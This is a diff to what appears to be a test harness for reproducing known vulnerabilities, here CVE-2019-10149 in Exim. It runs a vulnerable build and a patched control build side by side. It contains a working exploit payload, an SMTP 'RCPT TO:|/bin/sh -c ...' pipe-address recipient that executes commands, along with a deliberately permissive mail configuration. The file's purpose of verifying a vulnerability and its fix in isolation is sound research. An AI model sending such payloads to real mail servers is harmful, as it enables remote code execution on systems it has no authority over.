@@ -279,15 +279,19 @@ def transaction_images_p5(key):
 
 
 
-CLASSES = [
+P5_CLASSES = [
     (P5VulnerableTests, "bash-4.3-base", transaction_images_p5),
     (P5ControlTests, "bash-5.1.16", transaction_images_p5),
+]
+CLASSES = P5_CLASSES + [
+    (P7VulnerableTests, "exim-4.89-deb9u3", transaction_images_p7),
+    (P7ControlTests, "exim-4.89-deb9u7", transaction_images_p7),
 ]
 
 
 def main():
     launch.OUTPUT.mkdir(parents=True, exist_ok=True)
-    path = launch.OUTPUT / "issue213-report.json"
+    path = launch.OUTPUT / "issue213-report.json"  # single M3 bundle: P5+P7 legs
     path.unlink(missing_ok=True)
     launch.prerequisites()
     launch.verify_assets()
@@ -337,3 +341,177 @@ def main():
 
 if __name__ == "__main__":
     sys.exit(main())
+
+
+# ---------------------------------------------------------------------------
+# P7 — CVE-2019-10149 (Exim The Return of the WIZard), imported from the
+# Debian stretch snapshot (daemon-light 4.89-2+deb9u3 vulnerable / u7
+# DSA-4469-1 fixed control, the same source pair). The daemon runs on the
+# guest loopback; SMTP transactions ride the same fixture TCP bridge as the
+# P2 HTTP transactions (the ingress forwards the body verbatim, so the SMTP
+# verbs are just body bytes). The recipient contains the classic pipe
+# address form; exim's delivery path executes it via the configured pipe
+# transport. Oracle: host-side control-channel sentinel, never guest
+# self-report (the M1 discipline).
+import import_p7_exim
+
+P7_HTTPDAEMON_ON = (b"daemon-on /lib/ld-linux-x86-64.so.2 /bin/exim4 -bd -odb "
+                    b"-q2m")
+P7_TCP_ON = b"tcp-on 25"
+P7_PROBE_SMTP = (b"EHLO p7\r\nMAIL FROM:<a@sovereign.p7>\r\n"
+                 b"RCPT TO:<probe@sovereign.p7>\r\nDATA\r\n\r\n.\r\nQUIT\r\n")
+# The classic pipe-address recipient (bare address form, as published).
+P7_EXPLOIT_SMTP = (b"MAIL FROM:<a@sovereign.p7>\r\n"
+                   b"RCPT TO:|/bin/sh -c id>/scratch/rce-sentinel\r\n"
+                   b"DATA\r\n\r\n.\r\nQUIT\r\n")
+P7_COND = (b"""primary_hostname = sovereign.p7
+domainlist local_domains = @ : localhost
+spool_directory = /scratch/spool
+log_file_path = /scratch/exim.log
+log_selector = -all
+smtp_accept_max = 4
+daemon_smtp_ports = 25
+qualify_domain = sovereign.p7
+never_users =
+no_local_from_check
+untrusted_set_sender = *
+begin acl
+acl_rcpt:
+  accept
+begin routers
+local_redirect:
+  driver = redirect
+  allow_pipe
+  data = $local_part
+  pipe_transport = local_pipe
+  file_transport = local_file
+  cannot_route_message = unknown user
+begin transports
+local_pipe:
+  driver = pipe
+  return_output
+  log_defer_output = false
+local_file:
+  driver = appendfile
+  file = /scratch/deliv
+  user = Debian-exim
+""")
+P7_PASSWD = b"root:x:0:0:root:/root:/bin/false\nDebian-exim:x:65534:65534::/scratch:/bin/false\n"
+P7_GROUP = b"root:x:0:\nDebian-exim:x:65534:\n"
+
+
+class P7Base(issue_212.ServiceBase):
+    SUFFIX = "p7"
+    daemon_on = P7_HTTPDAEMON_ON
+    tcp_on = P7_TCP_ON
+    probe = P7_PROBE_SMTP
+    probe_want = b"250"
+
+    def _shock(self, tag):
+        return bounded(tag, P7_EXPLOIT_SMTP)
+
+
+class P7VulnerableTests(P7Base):
+    root_key = "exim-4.89-deb9u3"
+
+    def test_smtp_service_accepts_and_delivers(self):
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            status, reply = self.exploit(instance, bounded("P7 probe", P7_PROBE_SMTP))
+            self.assertIn(b"250", reply, "the SMTP service did not accept the probe message")
+            self.assertTrue(self.sentinel(instance) == b"",
+                            "the probe must not write the exploit sentinel")
+        self.record("p7_positive_control_smtp", positive_control=True,
+                    note="the SMTP service accepts and delivers a plain message")
+
+    def test_pipe_recipient_executes_and_writes_the_host_read_sentinel(self):
+        evidence = []
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            self.assertEqual(self.sentinel(instance), b"")
+            status, reply = self.exploit(instance, self._shock("P7 pipe rcpt"))
+            time.sleep(2.0)
+            sentinel = self.sentinel(instance)
+            self.assertTrue(sentinel.startswith(b"uid="),
+                            "the pipe recipient never delivered: "
+                            f"status {status!r} reply {reply[:200]!r}")
+            evidence.append(dict(principal=instance[1].principal,
+                                 status=status.decode(),
+                                 sentinel_uid=sentinel.decode()[:16]))
+        self.record("p7_cve_2019_10149_rce",
+                    exploit_result="SUCCEEDED", evidence=evidence,
+                    note="pipe-recipient address executed via the daemon's "
+                         "own delivery path (CVE-2019-10149); observed "
+                         "host-side via the control-channel sentinel")
+
+
+class P7ControlTests(P7Base):
+    root_key = "exim-4.89-deb9u7"
+
+    def test_smtp_service_accepts_and_delivers_too(self):
+        status, reply = self.exploit(self.a, bounded("P7 ctl probe", P7_PROBE_SMTP))
+        self.assertIn(b"250", reply, "the fixed daemon did not accept the probe")
+        self.record("p7_control_positive", positive_control=True)
+
+    def test_identical_pipe_recipient_does_not_execute(self):
+        attempts = []
+        for instance in [self.a, self.b]:
+            self.enable(instance)
+            self.assertEqual(self.sentinel(instance), b"")
+            status, reply = self.exploit(instance, self._shock("P7 ctl pipe"))
+            time.sleep(2.0)
+            self.assertNotIn(b"uid=", self.sentinel(instance),
+                             "the fixed daemon executed the pipe recipient")
+            attempts.append(dict(principal=instance[1].principal,
+                                 status=status.decode(),
+                                 sentinel_written=False))
+        self.record("p7_patched_control_no_reproduction",
+                    exploit_result="FAILED",
+                    note="identity claim holds: same SMTP bytes, DSA-4469-1 fix "
+                         "refuses the pipe-recipient address",
+                    attempts=len(attempts), evidence=attempts)
+
+
+def transaction_images_p7(key):
+    """Import the exim deb stack for `key` and pack the P7 scenario image."""
+    import_p7_exim.main(key)
+    report = issue_212.read_report(import_p7_exim.REPORT)
+    if report["outcome"] != "OBTAINED":
+        print(json.dumps(dict(scenario="P7", artifact=key,
+                              replacement=report["outcome"],
+                              reason=report.get("reason", ""))))
+        return None, '', 0, dict()
+    exim_staged = Path(report["staged"])
+    launch.require(exim_staged.is_file(), f"the staged exim is missing: {exim_staged}")
+    conf = tempfile.NamedTemporaryFile("w+b", suffix="-exim4.conf", delete=False)
+    conf.write(P7_COND)
+    conf.close()
+    passwd = tempfile.NamedTemporaryFile("w+b", suffix="-passwd", delete=False)
+    passwd.write(P7_PASSWD)
+    passwd.close()
+    group = tempfile.NamedTemporaryFile("w+b", suffix="-group", delete=False)
+    group.write(P7_GROUP)
+    group.close()
+    busybox = launch.ASSETS / "image-busybox"
+    payloads = issue_212.image_payloads(
+        ("etc/exim4.conf", str(conf.name)),
+        ("etc/passwd", str(passwd.name)),
+        ("etc/group", str(group.name)),
+        ("bin/sh", str(busybox)),
+        ("bin/cat", str(busybox)),
+        ("bin/id", str(busybox)),
+    )
+    libraries = [{"destination": f"lib/{name}", "source": str(DEST / name),
+                  "sha256": sha}
+                 for name, sha in report["binaries"].items()
+                 if name not in ("exim4", "ldd_summary", "ldd_lines")]
+    manifest = dict(
+        interpreter=str(exim_staged),
+        libraries=libraries,
+        payloads=payloads,
+        interpreter_destination="bin/exim4",
+    )
+    root = issue_212.pack_image("p7", key, report, manifest)
+    return (root, report["binaries"]["exim4"], len(manifest["payloads"]),
+            dict(source_deb_sha256=report["binaries"]["exim4"],
+                 closure_count=len(libraries)))
